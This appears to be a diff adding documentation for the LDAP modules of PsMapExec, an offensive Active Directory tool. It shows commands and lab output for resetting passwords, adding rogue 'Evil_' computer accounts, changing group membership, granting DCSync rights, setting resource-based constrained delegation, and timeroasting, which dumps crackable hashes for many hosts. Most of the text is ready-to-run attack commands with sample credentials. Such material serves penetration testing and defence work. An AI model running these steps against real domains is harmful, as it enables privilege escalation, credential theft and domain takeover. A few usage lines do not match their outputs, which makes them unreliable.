+Removes **ALL** SPNs from the target account
+
+```powershell
+PsMapExec ldap -Targets DC01 -Module RemoveSPN -TargetDN "CN=Moe,CN=Users,DC=SECURITY,DC=LOCAL"
+```
+```
+PS > PsMapExec ldap -Targets DC01 -Module RemoveSPN -TargetDN "CN=Moe,CN=Users,DC=SECURITY,DC=LOCAL"
+
+LDAP   10.10.10.100    DC01.security.local   Windows Server 2022 Standard   [+] SUCCESS
+
+[*] Successfully Unset SPNs for CN=Moe,CN=Users,DC=SECURITY,DC=LOCAL
+```
+
+### AddToGroup
+
+Adds a specified object to a group
+
+```powershell
+PsMapExec ldap -Targets DC01 -Username Arbiter -Password "Password123!" -Module AddToGroup -GroupDN "CN=Spicy_Admins,CN=Users,DC=SECURITY,DC=LOCAL" -TargetDN "CN=Moe,CN=Users,DC=SECURITY,DC=LOCAL"
+```
+```
+PS > PsMapExec ldap -Targets DC01 -Module AddToGroup -GroupDN "CN=Spicy_Admins,CN=Users,DC=SECURITY,DC=LOCAL" -TargetDN "CN=Moe,CN=Users,DC=SECURITY,DC=LOCAL"
+
+LDAP   10.10.10.100    DC01.security.local   Windows Server 2022 Standard   [+] SUCCESS
+
+[*] Successfully added CN=Moe,CN=Users,DC=SECURITY,DC=LOCAL to CN=Spicy_Admins,CN=Users,DC=SECURITY,DC=LOCAL
+```
+
+### RemoveFromGroup
+
+Removes a specified object from a group
+
+```powershell
+PsMapExec ldap -Targets DC01 -Username Arbiter -Password "Password123!" -Module RemoveFromGroup -GroupDN "CN=Spicy_Admins,CN=Users,DC=SECURITY,DC=LOCAL" -TargetDN "CN=Moe,CN=Users,DC=SECURITY,DC=LOCAL"
+```
+```
+PS > PsMapExec ldap -Targets DC01 -Module RemoveFromGroup -GroupDN "CN=Spicy_Admins,CN=Users,DC=SECURITY,DC=LOCAL" -TargetDN "CN=Moe,CN=Users,DC=SECURITY,DC=LOCAL"
+
+LDAP   10.10.10.100    DC01.security.local   Windows Server 2022 Standard   [+] SUCCESS
+
+[*] Successfully removed CN=Moe,CN=Users,DC=SECURITY,DC=LOCAL from CN=Spicy_Admins,CN=Users,DC=SECURITY,DC=LOCAL
+```
+
+### ToggleAccount
+
+Enables / Disabled the specified user or computer account
+
+```powershell
+PsMapExec ldap -Targets DC01 -Username Arbiter -Password "Password123!" -Module ToggleAccount -TargetDN "CN=Moe,CN=Users,DC=SECURITY,DC=LOCAL"
+```
+```
+PS > PsMapExec ldap -Targets DC01 -Module ToggleAccount -TargetDN "CN=Moe,CN=Users,DC=SECURITY,DC=LOCAL"
+
+LDAP   10.10.10.100    DC01.security.local   Windows Server 2022 Standard   [+] SUCCESS
+
+[*] Disabled Account CN=Moe,CN=Users,DC=SECURITY,DC=LOCAL
+
+PS > PsMapExec ldap -Targets DC01 -Module ToggleAccount -TargetDN "CN=Moe,CN=Users,DC=SECURITY,DC=LOCAL"
+
+LDAP   10.10.10.100    DC01.security.local   Windows Server 2022 Standard   [+] SUCCESS
+
+[*] Enabled Account CN=Moe,CN=Users,DC=SECURITY,DC=LOCAL
+```
+
+### ResetPassword
+
+Resets the password of the account to a random value
+
+```powershell
+PsMapExec ldap -Targets DC01 -Username Arbiter -Password "Password123!" -Module ResetPassword -TargetDN "CN=Moe,CN=Users,DC=SECURITY,DC=LOCAL"
+```
+```
+PS > PsMapExec ldap -Targets DC01 -Module ResetPassword -TargetDN "CN=Moe,CN=Users,DC=SECURITY,DC=LOCAL"
+
+LDAP   10.10.10.100    DC01.security.local   Windows Server 2022 Standard   [+] SUCCESS
+
+[*] Successfully reset "CN=Moe,CN=Users,DC=SECURITY,DC=LOCAL" password to qupaI4fV1Y3BHeXd
+```
+
+### AddComputer
+
+Adds a new computer account "Evil\_\*" to the domain with a random value password
+
+```powershell
+PsMapExec ldap -Targets DC01 -Username Arbiter -Password "Password123!" -Module AddComputer
+```
+```
+PS > PsMapExec ldap -Targets DC01 -Module AddComputer
+
+LDAP   10.10.10.100    DC01.security.local   Windows Server 2022 Standard   [+] SUCCESS
+
+[*] Added Computer to security.local! 
+
+[*] Name     : Evil_fsBk 
+[*] Pass     : kfWG9Ro4TtJ216Um 
+[*] DN       : CN=Evil_fsBk,CN=Computers,DC=security,DC=local
+```
+
+### RemoveComputer
+
+Removes the specified computer account from the domain
+
+```powershell
+PsMapExec ldap -Targets DC01 -Username Arbiter -Password "Password123!" -Module RemoveComputer
+```
+```
+PS > PsMapExec ldap -Targets DC01 -Module RemoveComputer -TargetDN "CN=Evil_fsBk,CN=Computers,DC=security,DC=local"
+
+LDAP   10.10.10.100    DC01.security.local   Windows Server 2022 Standard   [+] SUCCESS
+
+[*] Successfully removed "CN=Evil_fsBk,CN=Computers,DC=security,DC=local" from the domain.
+```
+
+### Elevate
+
+Elevates the specified account to perform DCSync within the targeted DC's domain.
+
+```powershell
+PsMapExec ldap -Targets DC01 -Module Elevate -TargetDN "CN=Mendez,CN=Users,DC=SECURITY,DC=LOCAL"
+```
+```
+PS > PsMapExec ldap -Targets DC01 -Module Elevate -TargetDN "CN=Mendez,CN=Users,DC=SECURITY,DC=LOCAL"
+
+LDAP   10.10.10.100    DC01.security.local   Windows Server 2022 Standard   [+] SUCCESS
+
+[*] Retrieving SID of user 
+[*] User SID: S-1-5-21-1201573619-2117991115-2379797238-1120
+[*] Domain DN: DC=SECURITY,DC=LOCAL
+[*] Retrieving security descriptor for domain DC=SECURITY,DC=LOCAL
+[*] Retrieved current security descriptor
+[*] Added DCSync ACEs to security descriptor
+[+] Successfully granted DCSync rights to CN=Mendez,CN=Users,DC=SECURITY,DC=LOCAL
+```
+
+### AddRBCD
+
+Grant a trustee (-SID S-1-5-21-55... ) `ms-DS-Allowed-To-Act-On-Behalf-Of-Other-Identity` to the specified account
+
+```powershell
+PsMapExec ldap -Targets DC01 -Username Arbiter -Password "Password123!" -Module AddRBCD -TargetDN "CN=MSSQL01,CN=Computers,DC=SECURITY,DC=LOCAL" -SID "S-1-5-21-557848230-2785663121-4227600060-1105"
+```
+```
+PS > PsMapExec ldap -Targets DC01 -Module AddRBCD -TargetDN "CN=MSSQL01,CN=Computers,DC=SECURITY,DC=LOCAL" -SID "S-1-5-21-1201573619-2117991115-2379797238-1120"
+
+LDAP   10.10.10.100    DC01.security.local   Windows Server 2022 Standard   [+] SUCCESS
+
+[+] msDS-AllowedToActOnBehalfOfOtherIdentity successfully added on "CN=MSSQL01,CN=Computers,DC=SECURITY,DC=LOCAL" for SID: S-1-5-21-1201573619-2117991115-2379797238-1120
+```
+
+### RemoveRBCD
+
+Clears the `ms-DS-Allowed-To-Act-On-Behalf-Of-Other-Identity` attribute the for target.
+
+```powershell
+PsMapExec ldap -Targets DC01 -Module AddRBCD -TargetDN "CN=MSSQL01,CN=Computers,DC=SECURITY,DC=LOCAL"
+```
+```
+PS > PsMapExec ldap -Targets DC01 -Module RemoveRBCD -TargetDN "CN=MSSQL01,CN=Computers,DC=SECURITY,DC=LOCAL"
+
+LDAP   10.10.10.100    DC01.security.local   Windows Server 2022 Standard   [+] SUCCESS
+
+[+] msDS-AllowedToActOnBehalfOfOtherIdentity Removed from CN=MSSQL01,CN=Computers,DC=SECURITY,DC=LOCAL
+```
+
+### TimeRoast
+
+Performs authenticated timeroasting. Output for this module will be written to `$pwd\PME\TimeRoast`
+
+```powershell
+PsMapExec ldap -Targets DC01 -Module timeroast -ShowOutput
+```
+```
+PS > PsMapExec ldap -Targets DC01 -Module timeroast -ShowOutput
+
+LDAP   10.10.10.100    DC01.security.local   Windows Server 2022 Standard   [+] SUCCESS
+
+DC01:$sntp-ms$85ea8c46717179c44e2d4358d9fafef1$1c0111e900000000000a153a4c4f434cebd8870402c1cd95e1b8428bffbfcd0aebd8a3013eea6a6cebd8a3013eeade2f
+WS01:$sntp-ms$f87f9cb07b5979b50193fa4614263103$1c0111e900000000000a153a4c4f434cebd8870402fce746e1b8428bffbfcd0aebd8a3013f25bed6ebd8a3013f25ec22
+SECURITY-CA:$sntp-ms$75feee7f3fddb4a038737993000675f6$1c0111e900000000000a153a4c4f434cebd887040333764fe1b8428bffbfcd0aebd8a3013f5c4a83ebd8a3013f5c797d
+WS-APPLOCKER:$sntp-ms$337efdb73a5e4f938d2a26302d8085de$1c0111e900000000000a153a4c4f434cebd88704036526cbe1b8428bffbfcd0aebd8a3013f8dfe5aebd8a3013f8e2ba7
+SRV2012:$sntp-ms$d8cd7853133544cfec03ffc87be5df98$1c0111e900000000000a153a4c4f434cebd88704012b5441e1b8428bffbfcd0aebd8a301412b3b17ebd8a301412b6000
+MSSQL02:$sntp-ms$f696285150163570002d73046de06ebe$1c0111e900000000000a153a4c4f434cebd88704015f6fd2e1b8428bffbfcd0aebd8a301415f56a7ebd8a301415f7d3e
+WS07:$sntp-ms$4fd4bc375929f5f628b1f09a61ca380d$1c0111e900000000000a153a4c4f434cebd88704018c3603e1b8428bffbfcd0aebd8a301418c1b2bebd8a301418c451d
+MSSQL01:$sntp-ms$6722e0c81bc51cb901191b9222a35b75$1c0111e900000000000a153a4c4f434cebd8870401b634dae1b8428bffbfcd0aebd8a30141b61f0bebd8a30141b63eeb
+VULNCOMPUTER:$sntp-ms$b084c140db37a1685235eebe97cb6c1f$1c0111e900000000000a153a4c4f434cebd8870401106d35e1b8428bffbfcd0aebd8a3014528e77febd8a30145290c68
+Evil_yJbI:$sntp-ms$91537a27a87b1cd7280ba9ff460c272f$1c0111e900000000000a153a4c4f434cebd887040119c751e1b8428bffbfcd0aebd8a3014532419bebd8a30145326684
+```
+
+&nbsp;
+
+&nbsp;
+***
